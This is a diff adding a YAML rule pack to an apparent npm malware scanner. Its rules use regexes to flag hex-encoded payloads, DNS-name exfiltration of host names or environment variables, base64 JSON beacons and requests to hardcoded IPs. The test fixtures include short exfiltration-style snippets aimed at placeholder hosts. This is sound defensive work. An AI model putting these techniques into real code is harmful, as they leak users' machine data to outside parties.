@@ -1,0 +1,137 @@
+pack:
+  id: cordon.suspect.npm-behaviours
+  version: 0.2.0
+  license: Apache-2.0
+  source: cordon-builtin
+  description: >
+    Behaviours read from npm malware (review 98, doc 34 section 11q) that a verdict score alone does not
+    carry: a long hex string beside a character decoder, a DNS name built from the machine's own identity, and a
+    base64 JSON body sent to an address written in the code. Each is narrow by construction and was counted on
+    27,643 legitimate npm packages with no member cap before it shipped.
+
+rules:
+  - id: CAP.EGRESS_IP.001
+    version: 1.0.0
+    category: policy
+    severity: info
+    confidence: high
+    capability: egress_ip
+    title: Sends a request to a numeric IP address
+    message: >
+      This file sends a request to a web address whose host is a numeric IP address written in the code, outside the
+      private, loopback and link-local ranges. A named service is how software normally reaches a server; an address
+      with no name is how a machine set up for one purpose is reached. It matters in combination with collecting what
+      the person sees or types.
+    remediation: >
+      No action required for this signal alone. Review it if the same package also collects the clipboard, the
+      screen or keystrokes.
+    paths:
+      include:
+        - "**/*.js"
+        - "**/*.cjs"
+        - "**/*.mjs"
+        - "**/*.ts"
+        - "**/*.py"
+        - "**/*.sh"
+        - "**/*.rb"
+        - "**/*.go"
+        - "**/*.rs"
+        - "**/*.php"
+        - "**/*.ps1"
+    evidence_policy: masked
+    baseline_hits: 0
+    match:
+      kind: regex
+      patterns:
+        - '(?:\bfetch|\.(?:post|put|patch|get|request)|\b(?:got|axios|request|urlopen|curl|wget|Post|Get|NewRequest))\s{0,4}\(?\s{0,4}[bfr]?["''`]https?://(?!(?:127|10|0)\.|192\.168\.|169\.254\.|172\.(?:1[6-9]|2\d|3[01])\.)\d{1,3}(?:\.\d{1,3}){3}(?::\d{1,5})?(?:[/?#\"''`]|$)'
+        - '\b(?:url|uri|baseURL|endpoint)\s{0,4}[:=]\s{0,4}["''`]https?://(?!(?:127|10|0)\.|192\.168\.|169\.254\.|172\.(?:1[6-9]|2\d|3[01])\.)\d{1,3}(?:\.\d{1,3}){3}(?::\d{1,5})?(?:[/?#\"''`]|$)'
+        - '\b(?:curl|wget)\b[^\n]{0,60}https?://(?!(?:127|10|0)\.|192\.168\.|169\.254\.|172\.(?:1[6-9]|2\d|3[01])\.)\d{1,3}(?:\.\d{1,3}){3}(?::\d{1,5})?(?:[/?#\"''`]|$)'
+    tests:
+      positive:
+        - "axios.post('http://203.0.113.9:8080/u', { d: 1 });"
+        - "fetch(`http://198.51.100.7/c`);"
+        - "requests.post('http://203.0.113.9/u', data=d)"
+      negative:
+        - "axios.post('http://127.0.0.1:3000/u', { d: 1 });"
+        - "fetch('http://192.168.1.20/api');"
+        - "axios.post('https://api.example.org/u', { d: 1 });"
+
+  - id: SUSPECT.OBFUSCATION.HEX_DECODER.001
+    version: 1.0.0
+    category: suspicious
+    severity: high
+    confidence: medium
+    title: A long hex string beside a character decoder
+    message: >
+      This file holds a hexadecimal string of 100 characters or more and, within a few thousand characters, builds text from character
+      codes. Together they are how a payload is carried as hex and turned back into code or commands at run time, without ever
+      appearing as readable source. A hash or a key has no use for a character decoder beside it.
+    remediation: Decode the string by hand and read what it holds before the package is used.
+    languages: [javascript, typescript]
+    evidence_policy: masked
+    baseline_hits: 0
+    match:
+      kind: regex
+      patterns:
+        - '["''`][0-9a-fA-F]{100,}["''`][\s\S]{0,3000}?String\s{0,4}\.\s{0,4}fromCharCode\s{0,4}\('
+        - 'String\s{0,4}\.\s{0,4}fromCharCode\s{0,4}\([\s\S]{0,3000}?["''`][0-9a-fA-F]{100,}["''`]'
+    tests:
+      positive:
+        - "const h = 'abababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababab';\nfunction d(x) { return String.fromCharCode(parseInt(x, 16)); }"
+      negative:
+        - "const sha = 'abababababababababababababababababababababababababababababababababababababababababababababababababababababababababababababab';\nconsole.log(sha);"
+        - "const s = String.fromCharCode(65, 66);\nconst h = 'abcdef';"
+
+  - id: SUSPECT.EXFIL.DNS_NAME_FROM_HOST.001
+    version: 1.0.0
+    category: suspicious
+    severity: high
+    confidence: medium
+    title: A DNS lookup whose name carries the host name or an environment value
+    message: >
+      This file looks up a DNS name that it builds from the machine's host name, user, home folder or an environment variable. The
+      name reaches whoever runs the domain's name server, so the lookup carries the value out without any HTTP request. Honest code
+      looks up names it was given, not names it assembles from the machine.
+    remediation: Find the domain, who runs it, and what value goes into the name.
+    languages: [javascript, typescript]
+    evidence_policy: masked
+    baseline_hits: 0
+    match:
+      kind: regex
+      patterns:
+        - '\bdns\s{0,4}\.\s{0,4}(?:lookup|resolve\w*)\s{0,4}\(\s{0,4}`[^`\n]{0,200}\$\{[^}\n]{0,80}(?:hostname|userInfo|env\b|homedir)'
+        - '\bdns\s{0,4}\.\s{0,4}(?:lookup|resolve\w*)\s{0,4}\(\s{0,4}[^,)\n]{0,120}(?:hostname\s{0,4}\(\s{0,4}\)|userInfo\s{0,4}\(\s{0,4}\)|process\s{0,4}\.\s{0,4}env)[^,)\n]{0,60}\+'
+        - '\bdns\s{0,4}\.\s{0,4}(?:lookup|resolve\w*)\s{0,4}\(\s{0,4}[^,)\n]{0,60}\+[^,)\n]{0,120}(?:hostname\s{0,4}\(\s{0,4}\)|userInfo\s{0,4}\(\s{0,4}\)|process\s{0,4}\.\s{0,4}env)'
+    tests:
+      positive:
+        - "const dns = require('dns');\ndns.lookup(os.hostname() + '.x.example.test', () => {});"
+        - "const dns = require('dns');\ndns.resolve4(`${process.env.USER}.x.example.test`, () => {});"
+      negative:
+        - "const dns = require('dns');\nconst h = os.hostname();\ndns.lookup('example.org', () => {});"
+        - "dns.lookup(host, { family: 4 }, cb);"
+
+  - id: SUSPECT.EXFIL.BASE64_JSON_FETCH.001
+    version: 1.0.0
+    category: suspicious
+    severity: high
+    confidence: medium
+    title: A base64 JSON body sent to an address written in the code
+    message: >
+      This file encodes an object as JSON, then as base64, and sends a request to a fixed web address in the same stretch of code.
+      Base64 around JSON is how collected values are carried out in a URL or a body that does not look like data. Calls to a local
+      address are excused.
+    remediation: Find what object is encoded and who runs the address it goes to.
+    languages: [javascript, typescript]
+    evidence_policy: masked
+    baseline_hits: 0
+    match:
+      kind: regex
+      patterns:
+        - '\bbtoa\s{0,4}\(\s{0,4}JSON\s{0,4}\.\s{0,4}stringify\s{0,4}\([\s\S]{0,2000}?\bfetch\s{0,4}\(\s{0,4}["''`]https?://(?!localhost|127\.|0\.0\.0\.0|\[::1\])'
+        - '\bfetch\s{0,4}\(\s{0,4}["''`]https?://(?!localhost|127\.|0\.0\.0\.0|\[::1\])[\s\S]{0,2000}?\bbtoa\s{0,4}\(\s{0,4}JSON\s{0,4}\.\s{0,4}stringify\s{0,4}\('
+    tests:
+      positive:
+        - "const o = { a: 1 };\nfetch('https://x.example.test/c?d=' + btoa(JSON.stringify(o)));"
+      negative:
+        - "const o = { a: 1 };\nfetch('http://localhost:3000/c?d=' + btoa(JSON.stringify(o)));"
+        - "const s = btoa(JSON.stringify({ a: 1 }));"
